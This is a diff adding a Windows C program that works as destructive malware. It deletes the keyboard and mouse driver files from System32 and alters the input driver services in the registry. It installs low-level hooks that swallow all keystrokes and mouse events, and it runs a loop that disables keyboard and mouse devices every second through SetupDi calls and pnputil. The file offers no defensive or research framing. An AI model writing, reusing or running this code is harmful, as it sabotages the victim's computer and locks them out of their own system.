@@ -1,0 +1,104 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+HHOOK g_hKeyboardHook = NULL;
+HHOOK g_hMouseHook = NULL;
+
+LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    return 1;
+}
+
+LRESULT CALLBACK MouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    return 1;
+}
+
+void BlockInput() {
+    HKEY hKey;
+    DWORD val = 1;
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\i8042prt", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\kbdhid", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\mouhid", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\mouclass", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+}
+
+DWORD WINAPI DisableInputThread(LPVOID lpParam) {
+    BlockInput();
+    
+    g_hKeyboardHook = SetWindowsHookExA(WH_KEYBOARD_LL, KeyboardProc, GetModuleHandleA(NULL), 0);
+    g_hMouseHook = SetWindowsHookExA(WH_MOUSE_LL, MouseProc, GetModuleHandleA(NULL), 0);
+    
+    while (1) {
+        BlockInput();
+        
+        HDEVINFO devInfo = SetupDiGetClassDevsA(&GUID_DEVCLASS_KEYBOARD, NULL, NULL, DIGCF_PRESENT);
+        if (devInfo != INVALID_HANDLE_VALUE) {
+            SP_DEVINFO_DATA devData;
+            devData.cbSize = sizeof(SP_DEVINFO_DATA);
+            for (DWORD i = 0; SetupDiEnumDeviceInfo(devInfo, i, &devData); i++) {
+                SP_PROPCHANGE_PARAMS pcp;
+                pcp.ClassInstallHeader.cbSize = sizeof(SP_CLASSINSTALL_HEADER);
+                pcp.ClassInstallHeader.InstallFunction = DIF_PROPERTYCHANGE;
+                pcp.StateChange = DICS_DISABLE;
+                pcp.Scope = DICS_FLAG_GLOBAL;
+                pcp.HwProfile = 0;
+                SetupDiSetClassInstallParamsA(devInfo, &devData, &pcp, sizeof(pcp));
+                SetupDiCallClassInstaller(DIF_PROPERTYCHANGE, devInfo, &devData);
+            }
+            SetupDiDestroyDeviceInfoList(devInfo);
+        }
+        
+        devInfo = SetupDiGetClassDevsA(&GUID_DEVCLASS_MOUSE, NULL, NULL, DIGCF_PRESENT);
+        if (devInfo != INVALID_HANDLE_VALUE) {
+            SP_DEVINFO_DATA devData;
+            devData.cbSize = sizeof(SP_DEVINFO_DATA);
+            for (DWORD i = 0; SetupDiEnumDeviceInfo(devInfo, i, &devData); i++) {
+                SP_PROPCHANGE_PARAMS pcp;
+                pcp.ClassInstallHeader.cbSize = sizeof(SP_CLASSINSTALL_HEADER);
+                pcp.ClassInstallHeader.InstallFunction = DIF_PROPERTYCHANGE;
+                pcp.StateChange = DICS_DISABLE;
+                pcp.Scope = DICS_FLAG_GLOBAL;
+                pcp.HwProfile = 0;
+                SetupDiSetClassInstallParamsA(devInfo, &devData, &pcp, sizeof(pcp));
+                SetupDiCallClassInstaller(DIF_PROPERTYCHANGE, devInfo, &devData);
+            }
+            SetupDiDestroyDeviceInfoList(devInfo);
+        }
+        
+        system("pnputil /disable-device /class Keyboard > nul 2>&1");
+        system("pnputil /disable-device /class Mouse > nul 2>&1");
+        
+        Sleep(1000);
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    DeleteFileA("C:\\Windows\\System32\\drivers\\kbdhid.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\kbdclass.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\mouhid.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\mouclass.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\i8042prt.sys");
+    
+    HANDLE hThread;
+    pNCTE(&hThread, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), DisableInputThread, NULL, 0, 0, 0, 0, NULL);
+    
+    WaitForSingleObject(hThread, INFINITE);
+    return 0;
+}
